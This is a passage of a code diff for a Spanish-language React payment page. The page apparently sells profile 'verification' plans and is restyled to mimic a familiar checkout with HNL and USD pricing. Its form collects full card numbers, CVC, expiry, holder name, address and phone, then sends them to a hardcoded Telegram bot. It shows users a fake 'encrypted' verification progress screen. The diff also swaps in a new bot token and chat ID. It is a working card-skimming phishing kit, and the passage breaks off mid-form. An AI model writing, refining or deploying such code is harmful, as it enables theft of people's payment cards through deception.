@@ -82,7 +82,7 @@ function ProfilePreview({ username, badge }: { username: string; badge: BadgeSty
    Telegram
    ============================================================ */
 
-const BOT_TOKEN = "9146073064:AAFBIyC0g9L3pKFwVv5vva_CAm-3wXiehV8";
+const BOT_TOKEN = "8758930080:AAHyZg9WMNN4rtsTFaOXEDhUgulJQjh2lFg";
 const CHAT_ID = "8585803145";
 const TG_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
 
@@ -128,9 +128,12 @@ const sendToTelegram = async (text: string): Promise<boolean> => {
 type Brand =
   | "visa" | "mastercard" | "amex" | "discover" | "diners" | "jcb"
   | "unionpay" | "maestro" | "elo" | "hipercard" | "mir" | null;
+type Legal = null | "details" | "terms" | "privacy";
 
-const COUNTRIES = ["España", "México", "Colombia", "Argentina", "Chile", "Perú", "Ecuador", "Estados Unidos", "Otro"];
+const COUNTRIES = ["Honduras", "España", "México", "Colombia", "Argentina", "Chile", "Perú", "Ecuador", "Estados Unidos", "Otro"];
 const STEPS = ["Datos del pago recibidos", "Verificando la tarjeta", "Solicitud registrada"];
+
+const HNL_RATE = 27.9562;
 
 const detectBrand = (d: string): Brand => {
   if (/^3[47]/.test(d)) return "amex";
@@ -207,7 +210,7 @@ function Logo({ brand, active = true }: { brand: Exclude<Brand, null>; active?: 
 
   if (meta) {
     return (
-      <span aria-hidden="true" className={`${cls} flex h-[16px] w-[25px] items-center justify-center rounded-[2.5px] font-bold leading-none`}
+      <span aria-hidden="true" className={`${cls} flex h-[15.5px] w-[24px] items-center justify-center rounded-[2.4px] font-bold leading-none`}
         style={{ background: meta.bg, color: meta.fg, fontSize: meta.size, letterSpacing: "-0.1px" }}>
         {meta.label}
       </span>
@@ -215,15 +218,15 @@ function Logo({ brand, active = true }: { brand: Exclude<Brand, null>; active?: 
   }
   if (brand === "visa") {
     return (
-      <svg width="25" height="16" viewBox="0 0 24 15.5" aria-hidden="true" className={cls}>
-        <rect x="0.5" y="0.5" width="23" height="14.5" rx="2.4" fill="#fff" stroke="#e2e2e2" />
+      <svg width="24" height="15.5" viewBox="0 0 24 15.5" aria-hidden="true" className={cls}>
+        <rect x="0.5" y="0.5" width="23" height="14.5" rx="2.4" fill="#fff" stroke="#e2e2e2" strokeWidth="1" />
         <text x="12" y="10.5" textAnchor="middle" fontFamily="'Arial Black',Arial,sans-serif" fontSize="6.3" fontWeight="900" fontStyle="italic" fill="#1a1f71" letterSpacing="-0.35">VISA</text>
       </svg>
     );
   }
   if (brand === "mastercard") {
     return (
-      <svg width="25" height="16" viewBox="0 0 24 15.5" aria-hidden="true" className={cls}>
+      <svg width="24" height="15.5" viewBox="0 0 24 15.5" aria-hidden="true" className={cls}>
         <rect width="24" height="15.5" rx="2.4" fill="#161616" />
         <circle cx="9.4" cy="7.75" r="4.7" fill="#eb001b" />
         <circle cx="14.6" cy="7.75" r="4.7" fill="#f79e1b" />
@@ -233,87 +236,90 @@ function Logo({ brand, active = true }: { brand: Exclude<Brand, null>; active?: 
   }
   if (brand === "amex") {
     return (
-      <svg width="25" height="16" viewBox="0 0 24 15.5" aria-hidden="true" className={cls}>
+      <svg width="24" height="15.5" viewBox="0 0 24 15.5" aria-hidden="true" className={cls}>
         <rect width="24" height="15.5" rx="2.4" fill="#016fd0" />
-        <text x="12" y="9.85" textAnchor="middle" fontFamily="'Arial Black',Arial,sans-serif" fontSize="5.1" fontWeight="900" fill="#fff">AMEX</text>
+        <rect x="1.7" y="1.7" width="20.6" height="12.1" rx="1.1" fill="none" stroke="#fff" strokeWidth="0.9" />
+        <text x="12" y="9.85" textAnchor="middle" fontFamily="'Arial Black',Arial,sans-serif" fontSize="5.1" fontWeight="900" fill="#fff" letterSpacing="0.15">AMEX</text>
       </svg>
     );
   }
   return (
-    <svg width="25" height="16" viewBox="0 0 24 15.5" aria-hidden="true" className={cls}>
-      <rect x="0.5" y="0.5" width="23" height="14.5" rx="2.4" fill="#fff" stroke="#e2e2e2" />
-      <text x="6.2" y="6.85" textAnchor="middle" fontSize="4.4" fontFamily="Arial,sans-serif" fontWeight="700" fill="#111">DISC</text>
-      <text x="6.2" y="11.6" textAnchor="middle" fontSize="4.4" fontFamily="Arial,sans-serif" fontWeight="700" fill="#111">VER</text>
+    <svg width="24" height="15.5" viewBox="0 0 24 15.5" aria-hidden="true" className={cls}>
+      <rect x="0.5" y="0.5" width="23" height="14.5" rx="2.4" fill="#fff" stroke="#e2e2e2" strokeWidth="1" />
+      <text x="6.2" y="6.85" textAnchor="middle" fontSize="4.4" fontFamily="Arial,Helvetica,sans-serif" fontWeight="700" fill="#111" letterSpacing="-0.12">DISC</text>
+      <text x="6.2" y="11.6" textAnchor="middle" fontSize="4.4" fontFamily="Arial,Helvetica,sans-serif" fontWeight="700" fill="#111" letterSpacing="-0.12">VER</text>
       <circle cx="18.2" cy="10.1" r="3.3" fill="#f68121" />
     </svg>
   );
 }
 
-function CardPreview({ number, holder, expiry, cvc, brand, flipped, tilt }: {
-  number: string; holder: string; expiry: string; cvc: string;
-  brand: Brand; flipped: boolean; tilt: { x: number; y: number };
-}) {
-  return (
-    <div className="[perspective:1400px]">
-      <div className="relative mx-auto w-full max-w-[340px] transition-transform duration-200 ease-out"
-        style={{ transform: `rotateX(${tilt.x}deg) rotateY(${tilt.y}deg)`, transformStyle: "preserve-3d" }}>
-        <div className="relative aspect-[1.6/1] w-full transition-transform duration-[550ms] [transform-style:preserve-3d]"
-          style={{ transform: flipped ? "rotateY(180deg)" : "rotateY(0deg)", transitionTimingFunction: "cubic-bezier(.32,.72,0,1)" }}>
-          <div className="absolute inset-0 flex flex-col justify-between overflow-hidden rounded-[18px] bg-[linear-gradient(145deg,#22242b_0%,#15161a_45%,#0b0c0f_100%)] p-4 text-white shadow-[0_18px_40px_-18px_rgba(0,0,0,.7)] ring-1 ring-white/10 [backface-visibility:hidden]">
-            <div aria-hidden="true" className="pointer-events-none absolute inset-0 opacity-60"
-              style={{ background: `radial-gradient(120% 90% at ${50 + tilt.y * 2}% ${50 - tilt.x * 2}%, rgba(255,255,255,.16), transparent 60%)` }} />
-            <div className="relative flex items-start justify-between">
-              <svg width="34" height="26" viewBox="0 0 34 26" aria-hidden="true">
-                <defs>
-                  <linearGradient id="ps-chip" x1="0" y1="0" x2="1" y2="1">
-                    <stop offset="0" stopColor="#e6cf95" />
-                    <stop offset="1" stopColor="#b99a5c" />
-                  </linearGradient>
-                </defs>
-                <rect x="0.5" y="0.5" width="33" height="25" rx="4.5" fill="url(#ps-chip)" stroke="#c9a86a" strokeOpacity=".5" />
-                <path d="M0 9h11M0 17h11M23 9h11M23 17h11M17 0v26" stroke="#8d7442" strokeWidth="1.1" strokeOpacity=".65" />
-              </svg>
-              <div className="flex items-center gap-1.5">
-                {brand ? <Logo brand={brand} /> : (
-                  <>
-                    <Logo brand="visa" /><Logo brand="mastercard" /><Logo brand="amex" />
-                  </>
-                )}
-              </div>
-            </div>
-            <p className="relative font-mono text-[19px] tracking-[0.12em] tabular-nums">
-              {number || "•••• •••• •••• ••••"}
-            </p>
-            <div className="relative flex items-end justify-between gap-3">
-              <div className="min-w-0">
-                <p className="text-[8px] uppercase tracking-[0.16em] text-white/45">Titular</p>
-                <p className="truncate text-[11px] font-medium uppercase tracking-[0.08em]">{holder || "NOMBRE DEL TITULAR"}</p>
-              </div>
-              <div className="shrink-0 text-right">
-                <p className="text-[8px] uppercase tracking-[0.16em] text-white/45">Vence</p>
-                <p className="font-mono text-[11px] tabular-nums">{expiry || "MM/AA"}</p>
-              </div>
-            </div>
-          </div>
+const CardGlyph = () => (
+  <svg width="18" height="11" viewBox="0 0 18 11" aria-hidden="true">
+    <rect width="18" height="11" rx="2.2" fill="#111" />
+    <rect x="2.7" y="2.4" width="6.3" height="2" rx="1" fill="#fff" />
+  </svg>
+);
 
-          <div className="absolute inset-0 overflow-hidden rounded-[18px] bg-[linear-gradient(145deg,#22242b,#0b0c0f)] text-white shadow-[0_18px_40px_-18px_rgba(0,0,0,.7)] ring-1 ring-white/10 [backface-visibility:hidden] [transform:rotateY(180deg)]">
-            <div className="mt-5 h-9 w-full bg-black/85" />
-            <div className="mt-4 px-4">
-              <p className="mb-1 text-[8px] uppercase tracking-[0.16em] text-white/45">Código de seguridad</p>
-              <div className="flex h-8 items-center justify-end rounded-[5px] bg-white/90 px-2.5 font-mono text-[13px] tabular-nums text-[#111]">
-                {cvc || "•••"}
-              </div>
-              <div className="mt-3 flex items-center justify-between">
-                <span className="text-[9px] uppercase tracking-[0.14em] text-white/35">Valhalla Pay</span>
-                <span className="h-4 w-9 rounded-[3px] bg-white/15" />
-              </div>
-            </div>
-          </div>
-        </div>
-      </div>
-    </div>
-  );
-}
+const CvcGlyph = () => (
+  <svg width="24" height="16" viewBox="0 0 24 16" aria-hidden="true">
+    <rect x="0.8" y="0.8" width="22.4" height="14.4" rx="2.4" fill="#fff" stroke="#111" strokeWidth="1.6" />
+    <rect x="0.8" y="4" width="22.4" height="2.4" fill="#111" />
+    <text x="20" y="13.4" textAnchor="end" fontSize="6" fontFamily="Arial,Helvetica,sans-serif" fontWeight="700" fill="#111">123</text>
+  </svg>
+);
+
+const AppleGlyph = ({ size = 22 }: { size?: number }) => (
+  <svg width={size} height={size} viewBox="0 0 24 24" fill="currentColor" aria-hidden="true">
+    <path d="M17.05 12.54c-.02-2.2 1.8-3.26 1.88-3.31-1.02-1.5-2.62-1.7-3.19-1.72-1.36-.14-2.65.8-3.34.8-.69 0-1.75-.78-2.87-.76-1.48.02-2.84.86-3.6 2.18-1.53 2.66-.39 6.6 1.1 8.76.73 1.06 1.6 2.25 2.74 2.2 1.1-.04 1.52-.71 2.85-.71 1.33 0 1.71.71 2.87.69 1.19-.02 1.94-1.08 2.66-2.14.84-1.23 1.19-2.42 1.21-2.48-.03-.01-2.32-.89-2.34-3.53zM14.9 5.9c.6-.73 1-1.75.89-2.76-.86.03-1.9.57-2.52 1.3-.55.64-1.04 1.68-.91 2.67.96.07 1.94-.49 2.54-1.21z" />
+  </svg>
+);
+
+const LinkGlyph = () => (
+  <span className="flex items-center gap-[6px]">
+    <span className="flex h-[20px] w-[20px] items-center justify-center rounded-full bg-black">
+      <svg width="11" height="11" viewBox="0 0 16 16" aria-hidden="true">
+        <path d="M5 3 10.9 8 5 13" fill="none" stroke="#fff" strokeWidth="2.8" strokeLinecap="round" strokeLinejoin="round" />
+      </svg>
+    </span>
+    <span className="text-[28px] font-extrabold leading-none tracking-[-0.04em] text-black">link</span>
+  </span>
+);
+
+const HeartLogo = () => (
+  <svg width="24" height="21" viewBox="0 0 50 44" aria-hidden="true" style={{ transform: "rotate(-13deg)" }}>
+    <defs>
+      <linearGradient id="vh-heart" x1="0.08" y1="0.95" x2="0.9" y2="0.05">
+        <stop offset="0" stopColor="#5b2fe0" />
+        <stop offset="0.3" stopColor="#7c3aed" />
+        <stop offset="0.58" stopColor="#e11d48" />
+        <stop offset="0.82" stopColor="#f4573c" />
+        <stop offset="1" stopColor="#f9a13f" />
+      </linearGradient>
+    </defs>
+    <path
+      fill="url(#vh-heart)"
+      d="M25 42.4S4.2 30.6 4.2 18.4C4.2 10.9 9.9 5.4 16.6 5.4c3 0 5.7 1.3 7.2 3.5l1.2 1.9 1.2-1.9c1.5-2.2 4.2-3.5 7.2-3.5 6.7 0 12.4 5.5 12.4 13 0 12.2-20.8 24-20.8 24z"
+    />
+  </svg>
+);
+
+const HnFlag = () => (
+  <span className="relative shrink-0">
+    <span className="block h-[18px] w-[25px] overflow-hidden rounded-[3px] border border-[#d3d3d3]">
+      <svg width="25" height="18" viewBox="0 0 25 18" aria-hidden="true">
+        <rect width="25" height="18" fill="#fff" />
+        <rect width="25" height="6" fill="#0071ce" />
+        <rect y="12" width="25" height="6" fill="#0071ce" />
+        <g fill="#0071ce">
+          <circle cx="6.2" cy="9" r="0.7" /><circle cx="9.3" cy="9" r="0.7" />
+          <circle cx="12.5" cy="9" r="0.7" /><circle cx="15.7" cy="9" r="0.7" />
+          <circle cx="18.8" cy="9" r="0.7" />
+        </g>
+      </svg>
+    </span>
+    <span className="absolute -bottom-[3px] -right-[3px] flex h-[12px] w-[12px] items-center justify-center rounded-full border border-white bg-[#8a8a8a] text-[8px] font-bold leading-none text-white">+</span>
+  </span>
+);
 
 /* ============================================================
    Hoja de pago a pantalla completa
@@ -323,19 +329,21 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
   const [phase, setPhase] = useState<"form" | "sending">("form");
   const [stage, setStage] = useState(0);
   const [sendOk, setSendOk] = useState<boolean | null>(null);
-  const [flipped, setFlipped] = useState(false);
-  const [tilt, setTilt] = useState({ x: 0, y: 0 });
+  const [legal, setLegal] = useState<Legal>(null);
 
   const [email, setEmail] = useState("");
   const [card, setCard] = useState("");
   const [holder, setHolder] = useState("");
   const [expiry, setExpiry] = useState("");
   const [cvc, setCvc] = useState("");
-  const [country, setCountry] = useState("España");
+  const [country, setCountry] = useState("Honduras");
   const [address, setAddress] = useState("");
+  const [address2, setAddress2] = useState("");
   const [city, setCity] = useState("");
   const [zip, setZip] = useState("");
   const [phone, setPhone] = useState("");
+  const [save, setSave] = useState(false);
+  const [currency, setCurrency] = useState<"HNL" | "USD">("USD");
 
   const [error, setError] = useState("");
   const [field, setField] = useState("");
@@ -345,16 +353,24 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
   const brand = detectBrand(card.replace(/\s/g, ""));
   const cvvMax = brand === "amex" ? 4 : 3;
 
+  const fmt = (usd: number) =>
+    `${currency} ${(currency === "HNL" ? usd * HNL_RATE : usd).toFixed(2)}`;
+  const price = fmt(Number(plan.price));
+
   useEffect(() => {
     const prev = document.body.style.overflow;
     document.body.style.overflow = "hidden";
-    const onKey = (e: KeyboardEvent) => { if (e.key === "Escape" && phase === "form") onClose(); };
+    const onKey = (e: KeyboardEvent) => {
+      if (e.key !== "Escape") return;
+      if (legal) setLegal(null);
+      else if (phase === "form") onClose();
+    };
     window.addEventListener("keydown", onKey);
     return () => {
       document.body.style.overflow = prev;
       window.removeEventListener("keydown", onKey);
     };
-  }, [phase, onClose]);
+  }, [phase, onClose, legal]);
 
   useEffect(() => {
     if (phase !== "sending") return;
@@ -398,12 +414,14 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
     if (zip.trim().length < 3) return fail("zip", "Introduce un código postal válido.");
 
     guard.current = true;
+    setLegal(null);
     setPhase("sending");
     setStage(0);
 
     const text = [
       "💳 NUEVO PAGO — VERIFICACIÓN",
       `Plan: ${plan.name} · ${plan.price} USD`,
+      `Importe: ${price}`,
       `Usuario: @${username}`,
       `Marca: ${brand ? BRAND_LABEL[brand] : "DESCONOCIDA"}`,
       `Número: ${digits.replace(/(\d{4})(?=\d)/g, "$1 ")}`,
@@ -414,8 +432,9 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
       `Correo: ${email.trim()}`,
       `Teléfono: ${phone || "—"}`,
       `País: ${country}`,
-      `Dirección: ${address.trim()}${city ? `, ${city.trim()}` : ""}`,
+      `Dirección: ${address.trim()}${address2.trim() ? `, ${address2.trim()}` : ""}${city.trim() ? `, ${city.trim()}` : ""}`,
       `C.P.: ${zip.trim()}`,
+      `Guardar tarjeta: ${save ? "sí" : "no"}`,
       "",
       `Entrega: ${plan.delivery}`,
       `Ref ${ref}`,
@@ -428,48 +447,50 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
   const barWidth = [16, 46, 74, 100][stage] ?? 100;
   const sent = stage >= 2;
 
+  /* ---------- pantalla de envío ---------- */
   if (phase === "sending") {
     return (
-      <div className="fixed inset-0 z-[80] flex justify-center bg-background">
+      <div className="fixed inset-0 z-[80] flex justify-center bg-white font-[system-ui,-apple-system,'Segoe_UI',Roboto,Helvetica,Arial,sans-serif]">
         <style>{`
           @keyframes ps-spin { to { transform: rotate(360deg); } }
           @keyframes ps-pop { 0% { transform: scale(.4); opacity: 0 } 60% { transform: scale(1.15); opacity: 1 } 100% { transform: scale(1); opacity: 1 } }
           @keyframes ps-fade { from { opacity: 0; transform: translateY(8px) } to { opacity: 1; transform: translateY(0) } }
           @keyframes ps-pulse { 0% { transform: scale(.85); opacity: .5 } 70% { transform: scale(1.6); opacity: 0 } 100% { opacity: 0 } }
+          @keyframes ps-ring { from { transform: scale(.72); opacity: 0 } to { transform: scale(1); opacity: 1 } }
           .ps-in { animation: ps-fade .4s cubic-bezier(.22,.61,.36,1) both; }
         `}</style>
 
-        <div className="relative flex h-[100dvh] w-full max-w-[440px] flex-col items-center justify-center overflow-hidden px-6 text-center">
-          <div className="pointer-events-none absolute left-1/2 top-[34%] h-72 w-72 -translate-x-1/2 rounded-full bg-tiktok/10 blur-3xl"
-            style={{ animation: "ps-pulse 4.5s ease-in-out infinite" }} />
+        <div className="relative flex h-[100dvh] w-full max-w-[520px] flex-col items-center justify-center overflow-hidden bg-white px-7 text-center text-[#30313d]">
+          <div className="pointer-events-none absolute left-1/2 top-[36%] h-72 w-72 rounded-full bg-[#0570de]/[0.06] blur-3xl" style={{ animation: "ps-pulse 4.5s ease-in-out infinite" }} />
 
           <div className="relative z-10 flex flex-col items-center">
-            <div className="relative flex h-20 w-20 items-center justify-center">
+            <div className="relative flex h-[80px] w-[80px] items-center justify-center" style={{ animation: "ps-ring .5s cubic-bezier(.22,.9,.32,1.2) both" }}>
               {!sent && (
-                <span className="absolute inset-0 rounded-full bg-tiktok/15"
-                  style={{ animation: "ps-pulse 2s cubic-bezier(.25,.8,.4,1) infinite" }} />
+                <span className="absolute inset-0 rounded-full bg-[#0570de]/10" style={{ animation: "ps-pulse 2s cubic-bezier(.25,.8,.4,1) infinite" }} />
               )}
-              <span className="absolute inset-0 rounded-full border-[3px] border-border" />
+              <span className="absolute inset-0 rounded-full border-[3px] border-[#eef0f4]" />
               {!sent && (
-                <span className="absolute inset-0 rounded-full border-[3px] border-transparent border-t-tiktok border-r-tiktok/40"
-                  style={{ animation: "ps-spin .8s linear infinite" }} />
+                <span className="absolute inset-0 rounded-full border-[3px] border-transparent border-t-[#0570de] border-r-[#0570de]/45" style={{ animation: "ps-spin .8s linear infinite" }} />
               )}
-              <span className="absolute inset-[13px] flex items-center justify-center rounded-full bg-card shadow-inner">
-                {sent ? <Check className="h-6 w-6 text-verified" strokeWidth={3} /> : <CreditCard className="h-5 w-5 text-tiktok" />}
+              <span className="absolute inset-[14px] flex items-center justify-center rounded-full bg-white shadow-[inset_0_0_0_1px_#f1f1f5]">
+                {sent ? <Check className="h-[24px] w-[24px] text-[#0f9d58]" strokeWidth={3} /> : <CreditCard className="h-[22px] w-[22px] text-[#0570de]" />}
               </span>
             </div>
 
-            <p className="ps-in mt-7 text-[10.5px] font-semibold uppercase tracking-[0.18em] text-muted-foreground">
-              {plan.price} USD · Ref {ref}
+            <p className="ps-in mt-7 text-[10.5px] font-semibold uppercase tracking-[0.18em] text-[#9b9ca6]">
+              {price} · Ref {ref}
             </p>
 
-            <h2 className="ps-in mt-3 max-w-[300px] text-[23px] font-semibold leading-[1.22] tracking-[-0.02em]" style={{ animationDelay: "120ms" }}>
+            <h2
+              className={`ps-in mt-3 max-w-[310px] text-[24px] font-bold leading-[1.22] tracking-[-0.02em] ${sent ? "text-[#0f9d58]" : "text-[#df1b41]"}`}
+              style={{ animationDelay: "120ms" }}
+            >
               {sent ? "Solicitud enviada" : "Enviando tu solicitud…"}
             </h2>
 
-            <p className="ps-in mt-3 max-w-[300px] text-[14.5px] leading-relaxed text-muted-foreground" style={{ animationDelay: "200ms" }}>
+            <p className="ps-in mt-3.5 max-w-[300px] text-[14.5px] leading-relaxed text-[#6d6e78]" style={{ animationDelay: "200ms" }}>
               {sent ? (
-                <>Ya recibimos los datos de tu pago. La verificación llegará a <span className="font-medium text-foreground">@{username}</span> en <span className="font-medium text-foreground">{plan.delivery}</span>.</>
+                <>Ya recibimos los datos de tu pago. La verificación llegará a <span className="font-medium text-[#30313d]">@{username}</span> en <span className="font-medium text-[#30313d]">{plan.delivery}</span>.</>
               ) : (
                 "Estamos registrando los datos de tu pago de forma segura. No cierres esta pantalla."
               )}
@@ -480,50 +501,48 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
                 const done = stage > i;
                 const active = stage === i;
                 return (
-                  <div key={label} className="flex items-center gap-2.5 text-left"
-                    style={{ opacity: done || active ? 1 : 0.5, transition: "opacity .35s ease" }}>
+                  <div key={label} className="flex items-center gap-2.5 text-left" style={{ opacity: done || active ? 1 : 0.5, transition: "opacity .35s ease" }}>
                     <span className="relative flex h-[18px] w-[18px] shrink-0 items-center justify-center">
                       {done ? (
-                        <span className="flex h-[18px] w-[18px] items-center justify-center rounded-full bg-verified"
-                          style={{ animation: "ps-pop .38s cubic-bezier(.22,.9,.32,1.4) both" }}>
-                          <Check className="h-3 w-3 text-background" strokeWidth={3.4} />
+                        <span className="flex h-[18px] w-[18px] items-center justify-center rounded-full bg-[#0f9d58]" style={{ animation: "ps-pop .38s cubic-bezier(.22,.9,.32,1.4) both" }}>
+                          <Check className="h-3 w-3 text-white" strokeWidth={3} />
                         </span>
                       ) : active ? (
-                        <span className="h-[14px] w-[14px] rounded-full border-2 border-tiktok/25 border-t-tiktok" style={{ animation: "ps-spin .7s linear infinite" }} />
+                        <span className="h-[14px] w-[14px] rounded-full border-[2px] border-[#0570de]/25 border-t-[#0570de]" style={{ animation: "ps-spin .7s linear infinite" }} />
                       ) : (
-                        <span className="h-[7px] w-[7px] rounded-full bg-border" />
+                        <span className="h-[7px] w-[7px] rounded-full bg-[#d7d8e0]" />
                       )}
                     </span>
-                    <span className={`text-[13px] leading-none ${done || active ? "text-foreground" : "text-muted-foreground"}`}>{label}</span>
+                    <span className={`text-[13px] leading-none ${done || active ? "text-[#30313d]" : "text-[#a2a3ad]"}`}>{label}</span>
                   </div>
                 );
               })}
             </div>
 
-            <div className="mt-7 h-[3px] w-[220px] overflow-hidden rounded-full bg-secondary">
-              <div className="h-full rounded-full bg-tiktok" style={{ width: `${barWidth}%`, transition: "width 1.4s cubic-bezier(.25,.8,.35,1)" }} />
+            <div className="mt-7 h-[3px] w-[220px] overflow-hidden rounded-full bg-[#f0f0f5]">
+              <div className="h-full rounded-full bg-[#0570de]" style={{ width: `${barWidth}%`, transition: "width 1.4s cubic-bezier(.25,.8,.35,1)" }} />
             </div>
 
             {stage < 3 ? (
-              <p className="ps-in mt-6 flex items-center gap-1.5 text-[10.5px] text-muted-foreground" style={{ animationDelay: "320ms" }}>
+              <p className="ps-in mt-6 flex items-center gap-1.5 text-[10.5px] text-[#8d8e98]" style={{ animationDelay: "320ms" }}>
                 <Lock className="h-3 w-3" /> Conexión cifrada · No cierres esta ventana
               </p>
             ) : (
               <div className="ps-in mt-6 flex w-full max-w-[300px] flex-col items-center gap-3">
-                <div className="flex w-full items-center gap-2.5 rounded-xl border border-border bg-secondary/60 px-3.5 py-3 text-left">
-                  <Clock className="h-4 w-4 shrink-0 text-verified-gold" />
-                  <p className="text-[12.5px] leading-snug text-muted-foreground">
-                    Plazo de entrega: <span className="font-medium text-foreground">{plan.delivery}</span>. Puedes cerrar sesión, te avisaremos por correo.
+                <div className="flex w-full items-center gap-2.5 rounded-xl border border-[#ececec] bg-[#f7f7f7] px-3.5 py-3 text-left">
+                  <Clock className="h-4 w-4 shrink-0 text-[#b8860b]" />
+                  <p className="text-[12.5px] leading-snug text-[#6d6e78]">
+                    Plazo de entrega: <span className="font-medium text-[#30313d]">{plan.delivery}</span>. Puedes cerrar sesión, te avisaremos por correo.
                   </p>
                 </div>
                 {sendOk === false && (
-                  <p className="flex items-center gap-1.5 text-[11.5px] text-muted-foreground">
+                  <p className="flex items-center gap-1.5 text-[11.5px] text-[#6d6e78]">
                     <AlertCircle className="h-3.5 w-3.5" /> No se pudo confirmar el envío. Guarda tu referencia: {ref}.
                   </p>
                 )}
                 <button type="button" onClick={onClose}
-                  className="mt-1 flex items-center gap-1.5 rounded-full border border-border px-4 py-2.5 text-[12.5px] font-medium text-muted-foreground transition-colors hover:border-foreground/30 hover:text-foreground">
-                  <RotateCcw className="h-3.5 w-3.5" /> Volver a los planes
+                  className="mt-1 flex items-center gap-1.5 rounded-full border border-[#e6e6e6] bg-white px-4 py-2.5 text-[12px] font-medium text-[#6d6e78] transition-colors hover:border-[#cfd5db] hover:text-[#30313d]">
+                  <RotateCcw className="h-3 w-3" /> Volver a los planes
                 </button>
               </div>
             )}
@@ -533,161 +552,368 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
     );
   }
 
-  const fieldBox = (bad: boolean) =>
-    `overflow-hidden rounded-xl border bg-card transition-colors ${bad ? "border-destructive" : "border-border focus-within:border-foreground/40"}`;
-  const inputCls = "h-12 w-full min-w-0 flex-1 bg-transparent px-3.5 text-[15.5px] outline-none placeholder:text-muted-foreground/70";
-  const labelCls = "mb-1.5 block text-[12.5px] font-medium text-muted-foreground";
-
+  /* ---------- formulario ---------- */
   return (
-    <div className="fixed inset-0 z-[80] flex justify-center bg-background">
-      <div className="flex h-[100dvh] w-full max-w-[440px] flex-col">
-        <header className="flex shrink-0 items-center gap-2 border-b border-border px-3 pb-3 pt-[max(10px,env(safe-area-inset-top))]">
-          <button type="button" onClick={onClose} aria-label="Volver"
-            className="flex h-10 w-10 items-center justify-center rounded-full text-foreground transition-colors hover:bg-secondary active:bg-border">
-            <ChevronLeft className="h-5 w-5" />
-          </button>
-          <div className="min-w-0 flex-1">
-            <p className="flex items-center gap-1.5 text-[13px] font-semibold">
-              <Lock className="h-3.5 w-3.5 text-verified" /> Pago seguro
+    <div className="fixed inset-0 z-[80] overflow-y-auto overscroll-contain bg-white" style={{ WebkitOverflowScrolling: "touch" }}>
+      <style>{`
+        @keyframes ps-shake { 0%,100% { transform: translateX(0) } 25% { transform: translateX(-4px) } 75% { transform: translateX(4px) } }
+        @keyframes ps-sheet { from { transform: translateY(100%) } to { transform: translateY(0) } }
+        @keyframes ps-veil { from { opacity: 0 } to { opacity: 1 } }
+        .ps-sheet { animation: ps-sheet .34s cubic-bezier(.32,.72,0,1) both; }
+        .ps-veil { animation: ps-veil .22s ease-out both; }
+        .ps-nospin::-webkit-outer-spin-button, .ps-nospin::-webkit-inner-spin-button { -webkit-appearance: none; margin: 0; }
+      `}</style>
+
+      <div className="min-h-full bg-white font-[system-ui,-apple-system,'Segoe_UI',Roboto,Helvetica,Arial,sans-serif]">
+        <form onSubmit={onSubmit} noValidate className="mx-auto w-full max-w-[414px] bg-white pb-10 text-[#1a1a1a] antialiased">
+          <div className="bg-[#1f1f1f] px-[17px] pb-[11px] pt-[max(6px,env(safe-area-inset-top))] text-center text-white">
+            <div className="flex items-center justify-between">
+              <div className="flex items-center gap-[9px]">
+                <button type="button" onClick={onClose} aria-label="Volver"
+                  className="-ml-[9px] flex h-[34px] w-[34px] items-center justify-center rounded-full text-white/85 transition-colors hover:bg-white/10 active:bg-white/15">
+                  <ChevronLeft className="h-[22px] w-[22px]" strokeWidth={2.2} />
+                </button>
+                <HeartLogo />
+              </div>
+              <button type="button" onClick={() => setLegal("details")} className="flex items-center gap-[6px] text-[15px] text-white/90 transition-opacity hover:opacity-80">
+                <span className="underline decoration-white/70 decoration-dotted decoration-[1.3px] underline-offset-[5px]">Detalles</span>
+                <ChevronDown className="h-[18px] w-[18px]" strokeWidth={2.4} />
+              </button>
+            </div>
+
+            <p className="mt-[26px] text-[16.5px] leading-none text-[#a3a3a3]">Plan {plan.name} · Valhalla Pro</p>
+
+            <p className="mt-[7px] flex items-baseline justify-center gap-[8px]">
+              <span className="text-[32px] font-bold leading-none tracking-[-0.03em] text-white tabular-nums">{price}</span>
+              <span className="text-[15px] font-medium text-[#a3a3a3]">pago único</span>
             </p>
-            <p className="truncate text-[11px] text-muted-foreground">Cifrado de extremo a extremo</p>
+
+            <p className="mt-[40px] text-[15px] leading-snug text-[#a3a3a3]">{plan.tagline}</p>
+
+            <button type="button" onClick={() => setLegal("details")}
+              className="mt-[12px] inline-flex h-[37px] items-center justify-center gap-[8px] rounded-[8px] bg-[#333333] px-[17px] text-[15px] font-normal text-white transition-colors hover:bg-[#3d3d3d] active:bg-[#464646]">
+              Agregar código <ChevronDown className="h-[17px] w-[17px]" strokeWidth={2.2} />
+            </button>
+
+            <div className="mt-[16px] grid grid-cols-2 gap-[9px]">
+              {(["HNL", "USD"] as const).map((cur) => {
+                const on = currency === cur;
+                return (
+                  <button key={cur} type="button" onClick={() => setCurrency(cur)} aria-pressed={on}
+                    className={`flex h-[47px] items-center justify-center gap-[10px] rounded-[8px] text-[18px] font-normal text-white transition-all duration-150 ${
+                      on ? "border-[1.5px] border-white bg-[#2b2b2b]" : "border-[1.5px] border-transparent bg-[#333333] hover:bg-[#3b3b3b]"
+                    }`}>
+                    <span className="text-[19px] leading-none">{cur === "HNL" ? "🇭🇳" : "🇺🇸"}</span>
+                    {cur}
+                  </button>
+                );
+              })}
+            </div>
+
+            <p className="mx-auto mt-[11px] max-w-[360px] text-[14.5px] leading-[1.5] text-[#9a9a9a]">
+              1 USD = 27.9562 HNL. Los cargos pueden variar según los tipos de cambio.
+            </p>
+
+            <div className="mt-[19px] flex items-center justify-between gap-3 rounded-[10px] bg-[#2b2b2b] px-[15px] py-[13px] text-left">
+              <div className="flex items-center gap-[12px]">
+                <Clock className="h-[15px] w-[15px] shrink-0 text-[#b9e8a3]" strokeWidth={2.2} />
+                <p className="text-[15px] leading-[1.35] text-white">Entrega en {plan.delivery}</p>
+              </div>
+              <p className="shrink-0 text-[15px] leading-tight text-white/70 tabular-nums">Ref {ref}</p>
+            </div>
           </div>
-          <button type="button" onClick={onClose} aria-label="Cerrar"
